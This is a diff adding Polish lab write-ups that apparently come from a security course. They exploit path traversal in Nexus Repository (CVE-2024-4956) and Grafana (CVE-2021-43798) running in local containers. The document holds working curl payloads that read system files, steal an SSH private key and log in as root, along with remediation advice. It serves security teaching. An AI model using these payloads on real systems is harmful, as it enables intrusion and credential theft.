@@ -125,3 +125,141 @@ a admin ma stałe `ID=1` → trywialna eskalacja uprawnień.
 - Długi, wysokoentropijny klucz HS256 (lub podpis asymetryczny RS256).
 - Nie opierać autoryzacji wyłącznie o pole z payloadu (`ID`); weryfikować rolę
   po stronie serwera względem bazy.
+
+---
+
+# Path Traversal 1.6 — Sonatype Nexus Repository (CVE-2024-4956, CWE-22)
+
+> **Cel:** nieautoryzowany path traversal w Nexus Repository 3.67.1 — odczyt
+> plików systemowych, znalezienie klucza SSH i zalogowanie się na serwer SSH.
+
+| | |
+|---|---|
+| **Aplikacja** | Nexus 3.67.1 (`docker-compose-cve-2024-4956.yml`) → `http://127.0.0.1:4956` |
+| **Serwer SSH** | `127.0.0.1:2022` (osobny kontener w tej samej sieci) |
+| **Podatność** | CVE-2024-4956 — path traversal bez uwierzytelnienia |
+
+## a) Uruchomienie
+```bash
+sudo docker compose -f docker-compose-cve-2024-4956.yml up -d
+# Nexus (Java) wstaje ~1-2 min; sprawdz: curl -s -o /dev/null -w "%{http_code}" http://127.0.0.1:4956/
+```
+> Uwaga: port 2022 bywa zajety przez stare kontenery — zwolnic (`docker stop ...`).
+
+## b) Odczyt plików przez path traversal
+Payload: ciag zakodowanych `%2F` na poczatku + sekwencje `../`. **Kluczowe
+`--path-as-is`** w curl, zeby klient nie "wyprostowal" sciezki:
+```bash
+PT="http://127.0.0.1:4956/%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F%2F../../../../../../../../../../../.."
+curl -s --path-as-is "$PT/etc/passwd"
+```
+Wynik (200) — m.in.:
+```
+root:x:0:0:root:/root:/bin/bash
+nexus:x:200:200:Nexus Repository Manager user:/opt/sonatype/nexus:/bin/false
+```
+
+![Path traversal → /etc/passwd (200)](screeny/pt16_passwd.png)
+
+## b) Znalezienie klucza SSH i logowanie
+Home danych Nexusa to `nexus-data` (hint). Klucz prywatny znaleziony pod:
+```bash
+curl -s --path-as-is "$PT/nexus-data/.ssh/id_rsa" -o nexus_id_rsa   # 200
+chmod 600 nexus_id_rsa
+# klucz publiczny ma komentarz: root@localhost
+```
+Logowanie na serwer SSH jako **root** (klucz pasuje):
+```bash
+ssh -i nexus_id_rsa -p 2022 -o StrictHostKeyChecking=no root@127.0.0.1
+# id -> uid=0(root) gid=0(root); hostname -> <kontener ssh_server>
+```
+
+![SSH jako root po wykradzeniu klucza](screeny/pt16_ssh_root.png)
+
+## d) Ocena krytyczności (CVSS 3.1 — propozycja)
+Nieuwierzytelniony odczyt dowolnych plików → kradziez klucza SSH → RCE/root na
+powiazanym serwerze:
+```
+CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N  => 7.5 (High)   # sam odczyt plikow
+```
+Z uwzglednieniem przejecia SSH (zmiana zakresu/pelna kontrola) realny wplyw jest
+wyzszy. Do weryfikacji na kalkulatorze NVD.
+
+## Na czym polega błąd (CWE-22)
+Nexus niepoprawnie dekoduje zakodowane `%2F` w sciezce URL, pozwalajac wyjsc
+poza katalog aplikacji i czytac dowolne pliki systemu — bez logowania.
+
+## Jak naprawić
+- Aktualizacja Nexus do wersji zalatanej (> 3.68.1).
+- Kanoniczna normalizacja i walidacja sciezek; odrzucanie `../` i zakodowanych
+  wariantow; serwowanie plikow tylko z dozwolonego katalogu (allowlist).
+- Nie trzymac kluczy SSH w katalogach dostepnych aplikacji webowej.
+
+---
+
+# Path Traversal 1.8 — Grafana (CVE-2021-43798, CWE-22)
+
+> **Cel:** arbitrary file read w Grafanie (8.0.0–8.3.0) przez endpoint
+> serwowania plikow pluginow `/public/plugins/{plugin}/` — odczyt plikow
+> systemowych bez uwierzytelnienia.
+
+| | |
+|---|---|
+| **Aplikacja** | Grafana podatna (`docker.io/mazurkatarzyna/cve-2021-43798`) → `http://127.0.0.1:3000` |
+| **Podatny endpoint** | `GET /public/plugins/<plugin>/<traversal>` |
+| **Warunek** | payload **po** nazwie istniejacego pluginu (`graph`,`alertlist`,`text`), URL **nienormalizowany** (`--path-as-is`) |
+
+## a) Uruchomienie
+```bash
+sudo docker run -dp 3000:3000 --name cve202143798 docker.io/mazurkatarzyna/cve-2021-43798:latest
+# curl -s -o /dev/null -w "%{http_code}" http://127.0.0.1:3000/   -> 302
+```
+
+## b) Odczyt plikow (path traversal)
+```bash
+B="http://127.0.0.1:3000/public/plugins/alertlist/../../../../../../../../.."
+curl -s --path-as-is "$B/etc/passwd"
+curl -s --path-as-is "$B/etc/hosts"
+curl -s --path-as-is "$B/etc/os-release"
+curl -s --path-as-is "$B/proc/self/environ"
+```
+Wyniki:
+```
+/etc/passwd     -> root:x:0:0:root:/root:/bin/ash ...        (200)
+/etc/hosts      -> 127.0.0.1 localhost ; 172.17.0.2 <id>     (200)
+/etc/os-release -> Alpine Linux v3.14 (VERSION_ID=3.14.3)    (200)
+/proc/self/environ -> 200, ale 0 B (patrz nizej)
+```
+
+![Grafana path traversal → /etc/passwd](screeny/pt18_passwd.png)
+
+> **Dlaczego `/proc/self/environ` jest puste:** pliki w `/proc` raportuja rozmiar
+> `0` w `stat`. Statyczny serwer Grafany (Go `http.ServeContent`) wysyla tyle
+> bajtow, ile deklaruje `stat` -> dla procfs = 0. Traversal **dociera** do pliku
+> (HTTP 200, nie 404), ale tresc sie nie streamuje. Zwykle pliki (`/etc/*`) maja
+> poprawny rozmiar i czytaja sie w calosci.
+>
+> **Kluczowe `--path-as-is`:** bez tego curl sam "wyprostuje" `../` i payload
+> nigdy nie dotrze do serwera (dostaniesz normalna strone pluginu).
+
+## Enumeracja pluginow
+Nazwa pluginu musi istniec. Wbudowane w Grafanie m.in.: `graph`, `alertlist`,
+`text`, `table`, `dashlist`, `pie-chart`, `graphite`, `prometheus`, `mysql`,
+`influxdb`, `stackdriver`, `cloudwatch`, `elasticsearch`. W Burp Intruder mozna
+je fuzzowac w pozycji `<plugin>` i obserwowac, ktore daja 200.
+
+## d) Ocena krytyczności (CVSS 3.1 — propozycja)
+Nieuwierzytelniony odczyt dowolnych plikow (konfiguracja, klucze, sekrety):
+```
+CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N  => 7.5 (High)
+```
+(oficjalnie CVE-2021-43798 oceniono 7.5). Do weryfikacji na kalkulatorze NVD.
+
+## Na czym polega błąd (CWE-22)
+Endpoint serwowania plikow pluginow doklejal sciezke z URL do katalogu pluginu
+bez kanonicznej walidacji, pozwalajac na `../` i wyjscie poza katalog.
+
+## Jak naprawić
+- Aktualizacja Grafany do >= 8.3.1 (lub 8.0.7/8.1.8/8.2.7).
+- Kanonikalizacja i walidacja sciezki; serwowanie tylko z katalogu pluginu
+  (clean path + prefix check), odrzucanie `../`.
